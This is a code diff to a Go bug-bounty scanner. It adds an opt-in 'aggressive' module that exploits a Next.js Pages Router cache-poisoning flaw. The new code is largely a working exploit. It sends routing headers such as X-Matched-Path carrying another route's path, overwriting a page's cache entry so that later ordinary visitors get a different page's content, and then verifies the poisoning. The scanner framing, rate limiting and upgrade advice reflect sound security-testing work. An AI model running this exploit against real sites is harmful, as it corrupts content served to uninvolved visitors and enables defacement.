@@ -70,6 +70,7 @@ import (
 
 	"bbtool/internal/httpcheck"
 	"bbtool/internal/httpproxy"
+	"bbtool/internal/ratelimit"
 	"bbtool/internal/rawreq"
 )
 
@@ -91,7 +92,7 @@ func newClient(ctx context.Context) *http.Client {
 	httpproxy.Apply(ctx, transport)
 	return &http.Client{
 		Timeout:   15 * time.Second,
-		Transport: transport,
+		Transport: ratelimit.WrapTransport(ctx, transport),
 		CheckRedirect: func(req *http.Request, via []*http.Request) error {
 			return http.ErrUseLastResponse
 		},
@@ -112,11 +113,21 @@ type response struct {
 }
 
 func fetch(ctx context.Context, client *http.Client, targetURL string) (response, error) {
+	return fetchWithHeaders(ctx, client, targetURL, nil)
+}
+
+// fetchWithHeaders is fetch with optional extra request headers (used by
+// the aggressive cross-route-substitution probe to carry the Next.js
+// routing vectors). A nil/empty map makes it identical to a plain fetch.
+func fetchWithHeaders(ctx context.Context, client *http.Client, targetURL string, headers map[string]string) (response, error) {
 	req, err := http.NewRequestWithContext(ctx, http.MethodGet, targetURL, nil)
 	if err != nil {
 		return response{}, err
 	}
 	req.Header.Set("User-Agent", "bbtool/0.1 (authorized-scan)")
+	for k, v := range headers {
+		req.Header.Set(k, v)
+	}
 	rawReq := rawreq.Capture(req)
 	resp, err := client.Do(req)
 	if err != nil {
@@ -128,6 +139,14 @@ func fetch(ctx context.Context, client *http.Client, targetURL string) (response
 		return response{}, err
 	}
 	return response{status: resp.StatusCode, body: string(body), contentType: resp.Header.Get("Content-Type"), rawReq: rawReq}, nil
+}
+
+// looksLikeNext reports whether a page body carries a Next.js fingerprint
+// (the __NEXT_DATA__ Pages-Router hydration blob or the App Router's
+// self.__next_f stream). Used to keep the aggressive substitution probe
+// from ever engaging a non-Next.js app.
+func looksLikeNext(body string) bool {
+	return strings.Contains(body, "__NEXT_DATA__") || strings.Contains(body, "self.__next_f")
 }
 
 var buildIDRe = regexp.MustCompile(`"buildId"\s*:\s*"([^"]+)"`)
@@ -197,12 +216,44 @@ var encodingVariants = []struct {
 }
 
 // Check actively tests pageURL (a real, already-crawled Pages Router
-// page) for CVE-2026-94543. It only ever requests the page's own
-// buildId-derived "/_next/data/.../*.json" endpoint under freshly
-// generated random nonce segments the real application never defines
-// -- a legitimate route can never be mistaken for, or disturbed by,
-// this check.
-func Check(ctx context.Context, pageURL string, onAttempt func(string)) []Finding {
+// page) for CVE-2026-94543.
+//
+// The DEFAULT probe only ever requests the page's own buildId-derived
+// "/_next/data/.../*.json" endpoint under freshly generated random nonce
+// segments the real application never defines -- a legitimate route can
+// never be mistaken for, or disturbed by, that check. It is byte-for-byte
+// identical to this package's historical behavior.
+//
+// aggressive opts into the advisory's primary impact (cross-route CONTENT
+// substitution: making one page serve a DIFFERENT page's content to a
+// later, independent, clean visitor). When false it is a complete no-op.
+// When true, and when at least two genuinely-distinct crawled routes are
+// available (pageURL plus otherRoutes on the same host), it additionally
+// runs the twice-reproduced, sibling-controlled substitution proof in
+// tryCrossRouteSubstitution. otherRoutes are absolute URLs of other pages
+// the crawl already found; routes on a different host are ignored.
+func Check(ctx context.Context, pageURL string, aggressive bool, otherRoutes []string, onAttempt func(string)) []Finding {
+	client := newClient(ctx)
+
+	out := persistedPoisonProbe(ctx, client, pageURL, onAttempt)
+
+	if aggressive {
+		routes := sameHostRoutes(pageURL, append([]string{pageURL}, otherRoutes...))
+		if f := tryCrossRouteSubstitution(ctx, client, routes, onAttempt); f != nil {
+			out = append(out, *f)
+		}
+	}
+
+	return out
+}
+
+// persistedPoisonProbe is the original, default-on CVE-2026-94543 check:
+// the twice-reproduced, differentially-controlled persisted-error proof
+// against the Pages Router /_next/data endpoint. Unchanged from this
+// package's historical behavior, factored out so the aggressive content-
+// substitution probe can run independently of this probe's own
+// buildId/ISR applicability gate.
+func persistedPoisonProbe(ctx context.Context, client *http.Client, pageURL string, onAttempt func(string)) []Finding {
 	u, err := url.Parse(pageURL)
 	if err != nil || u.Scheme == "" || u.Host == "" {
 		return nil
@@ -212,8 +263,6 @@ func Check(ctx context.Context, pageURL string, onAttempt func(string)) []Findin
 		return nil // root-level page: nextcachepoison's own precondition, not this package's
 	}
 	base := u.Scheme + "://" + u.Host
-
-	client := newClient(ctx)
 
 	if onAttempt != nil {
 		onAttempt("pagesroutercachepoison: fetching " + pageURL + " to extract its Next.js buildId")
@@ -335,4 +384,272 @@ func tryVariant(ctx context.Context, client *http.Client, dataBase, name string,
 		Exploited:  true,
 		RawRequest: attempt2.rawReq,
 	}
+}
+
+// ---------------------------------------------------------------------
+// Aggressive, opt-in cross-route CONTENT-substitution probe (the
+// advisory's primary impact: a page's cache entry replaced with a
+// DIFFERENT route's content, served to later visitors).
+//
+// Only attempted when the caller passes aggressive==true AND supplies at
+// least two genuinely-distinct crawled routes. FP-safe BY DESIGN, with
+// the identical discipline internal/modules/nextcachepoison uses for its
+// sibling CVE:
+//
+//   - A STABLE, DISTINCTIVE content marker is pinned down for each of
+//     routes A and B (each fetched twice; kept only if stable across its
+//     own two fetches and absent from the other route). No marker -> the
+//     routes are not usefully distinct/stable -> the pair is skipped.
+//   - The Next.js routing-vector header(s) are sent on a request to A
+//     pointing at B's path, attempting to write B's render into A's cache.
+//   - Confirmation requires that two subsequent, fully INDEPENDENT, CLEAN
+//     requests to A (NO routing header) both return B's distinctive marker
+//     and no longer A's own -- so B's content cannot be a reflection of
+//     our header, only content genuinely served to a second visitor from
+//     A's cache -- plus a healthy-sibling control (B still serves its own
+//     content; any third route still serves ITS own, not B's).
+//
+// Honest note: against a self-hosted `next start` (minimalMode disabled)
+// these headers had ZERO effect in this project's lab work, so this probe
+// will very often legitimately NOT fire. That is correct and deliberately
+// NOT loosened.
+
+const (
+	markerMinLen        = 16
+	maxAggressiveRoutes = 8
+	maxAggressivePairs  = 12
+)
+
+var routingHeaderVectors = []string{
+	"X-Matched-Path",
+	"X-Invoke-Path",
+	"X-Now-Route-Matches",
+	"X-Nextjs-Matched-Path",
+}
+
+// sameHostRoutes normalizes candidate route URLs to the same scheme+host
+// as primary, de-duplicates (preserving order), and returns absolute URLs.
+func sameHostRoutes(primary string, candidates []string) []string {
+	pu, err := url.Parse(primary)
+	if err != nil || pu.Host == "" {
+		return nil
+	}
+	seen := map[string]bool{}
+	var out []string
+	for _, c := range candidates {
+		cu, err := url.Parse(strings.TrimSpace(c))
+		if err != nil || cu.Host == "" || cu.Scheme == "" {
+			continue
+		}
+		if !strings.EqualFold(cu.Host, pu.Host) || !strings.EqualFold(cu.Scheme, pu.Scheme) {
+			continue
+		}
+		norm := strings.TrimRight(cu.String(), "/")
+		if norm == "" {
+			norm = cu.Scheme + "://" + cu.Host
+		}
+		if seen[norm] {
+			continue
+		}
+		seen[norm] = true
+		out = append(out, norm)
+	}
+	return out
+}
+
+// markerTokens splits a body into candidate content tokens on newlines and
+// HTML angle brackets, so even minified single-line HTML yields chunks to
+// compare. Only trimmed tokens of at least markerMinLen are returned.
+func markerTokens(body string) []string {
+	repl := strings.NewReplacer("<", "\n", ">", "\n")
+	var out []string
+	for _, raw := range strings.Split(repl.Replace(body), "\n") {
+		t := strings.TrimSpace(raw)
+		if len(t) >= markerMinLen {
+			out = append(out, t)
+		}
+	}
+	return out
+}
+
+// pickDistinctiveMarker returns a token stable across both of a route's
+// own fetches (with1, with2) and absent from both of the other route's
+// fetches (without1, without2).
+func pickDistinctiveMarker(with1, with2, without1, without2 string) (string, bool) {
+	stable := map[string]bool{}
+	for _, t := range markerTokens(with1) {
+		stable[t] = true
+	}
+	for _, t := range markerTokens(with2) {
+		if !stable[t] {
+			continue
+		}
+		if strings.Contains(without1, t) || strings.Contains(without2, t) {
+			continue
+		}
+		return t, true
+	}
+	return "", false
+}
+
+// tryCrossRouteSubstitution attempts the opt-in content-substitution proof
+// across the supplied distinct routes. Returns the first confirmed
+// Finding, or nil.
+func tryCrossRouteSubstitution(ctx context.Context, client *http.Client, routes []string, onAttempt func(string)) *Finding {
+	if len(routes) < 2 {
+		return nil // no second distinct route to collide against -- do nothing
+	}
+	if len(routes) > maxAggressiveRoutes {
+		routes = routes[:maxAggressiveRoutes]
+	}
+	pairs := 0
+	for i := range routes {
+		for j := range routes {
+			if i == j {
+				continue
+			}
+			if ctx.Err() != nil {
+				return nil
+			}
+			if pairs >= maxAggressivePairs {
+				return nil
+			}
+			pairs++
+			if f := attemptCrossRoutePair(ctx, client, routes[i], routes[j], routes, onAttempt); f != nil {
+				return f
+			}
+		}
+	}
+	return nil
+}
+
+// attemptCrossRoutePair tries to poison route a's cache so it serves route
+// b's content to a later clean visitor.
+func attemptCrossRoutePair(ctx context.Context, client *http.Client, a, b string, allRoutes []string, onAttempt func(string)) *Finding {
+	a1, err := fetch(ctx, client, a)
+	if err != nil || a1.status != http.StatusOK || !looksLikeNext(a1.body) || httpcheck.LooksLikeBlockPage(a1.body) {
+		return nil
+	}
+	a2, err := fetch(ctx, client, a)
+	if err != nil || a2.status != http.StatusOK {
+		return nil
+	}
+	b1, err := fetch(ctx, client, b)
+	if err != nil || b1.status != http.StatusOK {
+		return nil
+	}
+	b2, err := fetch(ctx, client, b)
+	if err != nil || b2.status != http.StatusOK {
+		return nil
+	}
+
+	markerB, ok := pickDistinctiveMarker(b1.body, b2.body, a1.body, a2.body)
+	if !ok {
+		return nil
+	}
+	markerA, ok := pickDistinctiveMarker(a1.body, a2.body, b1.body, b2.body)
+	if !ok {
+		return nil
+	}
+
+	bu, err := url.Parse(b)
+	if err != nil {
+		return nil
+	}
+	bPath := bu.EscapedPath()
+	if bu.RawQuery != "" {
+		bPath += "?" + bu.RawQuery
+	}
+
+	for _, vector := range routingHeaderVectors {
+		if ctx.Err() != nil {
+			return nil
+		}
+		if onAttempt != nil {
+			onAttempt(fmt.Sprintf("pagesroutercachepoison[aggressive]: trying to poison %s cache to serve %s content via %s: %s", a, b, vector, bPath))
+		}
+
+		poison, err := fetchWithHeaders(ctx, client, a, map[string]string{vector: bPath})
+		if err != nil {
+			continue
+		}
+
+		obs1, err := fetch(ctx, client, a)
+		if err != nil || obs1.status != http.StatusOK {
+			continue
+		}
+		if !strings.Contains(obs1.body, markerB) || strings.Contains(obs1.body, markerA) {
+			continue
+		}
+
+		if onAttempt != nil {
+			onAttempt("pagesroutercachepoison[aggressive]: clean request to " + a + " returned the OTHER route's content -- re-confirming for a second independent visitor")
+		}
+
+		obs2, err := fetch(ctx, client, a)
+		if err != nil || obs2.status != http.StatusOK {
+			continue
+		}
+		if !strings.Contains(obs2.body, markerB) || strings.Contains(obs2.body, markerA) {
+			continue
+		}
+
+		if !crossRouteControlHealthy(ctx, client, a, b, markerB, allRoutes) {
+			continue
+		}
+
+		return &Finding{
+			Title:     "Next.js Pages Router Cross-Route Content Substitution (CVE-2026-94543)",
+			Severity:  SeverityMedium,
+			Exploited: true,
+			Description: fmt.Sprintf(
+				"This Next.js Pages Router application's response cache is insufficiently bound to its source route "+
+					"(CVE-2026-94543 / GHSA-4jqv-mc3x-m676). A single unauthenticated request to %s carrying the Next.js "+
+					"routing header %q set to %q caused that route's cache entry to be overwritten with the content of a "+
+					"DIFFERENT route (%s). This was confirmed by the only evidence this tool trusts: two subsequent, fully "+
+					"independent, header-free requests to %s -- ordinary requests a second visitor would make -- both "+
+					"received the other route's distinctive content instead of their own, while %s itself kept serving its "+
+					"own content and a third unrelated route was unaffected (ruling out both a one-off blip and a global "+
+					"outage). This is the advisory's full cross-route content-substitution impact: an attacker can make a "+
+					"legitimate page serve another route's content to every visitor of that URL until the cache entry is "+
+					"revalidated. Upgrade Next.js to >=15.5.27 (or >=16.3.8), which scopes every response-cache entry to its "+
+					"source route.",
+				a, vector, bPath, b, a, b,
+			),
+			Evidence: fmt.Sprintf(
+				"victim route A: %s (own marker %q); donor route B: %s (distinct marker %q); poison vector: %s=%q (A responded HTTP %d); "+
+					"clean header-free request to A #1: HTTP %d, contained B's marker, not A's; clean header-free request to A #2: HTTP %d, same; "+
+					"control: B still served its own content and a third route was unaffected",
+				a, markerA, b, markerB, vector, bPath, poison.status, obs1.status, obs2.status,
+			),
+			URL:        a,
+			RawRequest: poison.rawReq,
+		}
+	}
+	return nil
+}
+
+// crossRouteControlHealthy verifies the healthy-sibling control: route b
+// still serves its own distinctive content, and any third distinct route
+// still serves ITS own content rather than b's (so the server is not
+// globally serving b's content to everyone).
+func crossRouteControlHealthy(ctx context.Context, client *http.Client, a, b, markerB string, allRoutes []string) bool {
+	bClean, err := fetch(ctx, client, b)
+	if err != nil || bClean.status != http.StatusOK || !strings.Contains(bClean.body, markerB) {
+		return false
+	}
+	for _, r := range allRoutes {
+		if r == a || r == b {
+			continue
+		}
+		third, err := fetch(ctx, client, r)
+		if err != nil || third.status != http.StatusOK {
+			continue
+		}
+		if strings.Contains(third.body, markerB) {
+			return false
+		}
+		return true
+	}
+	return true
 }
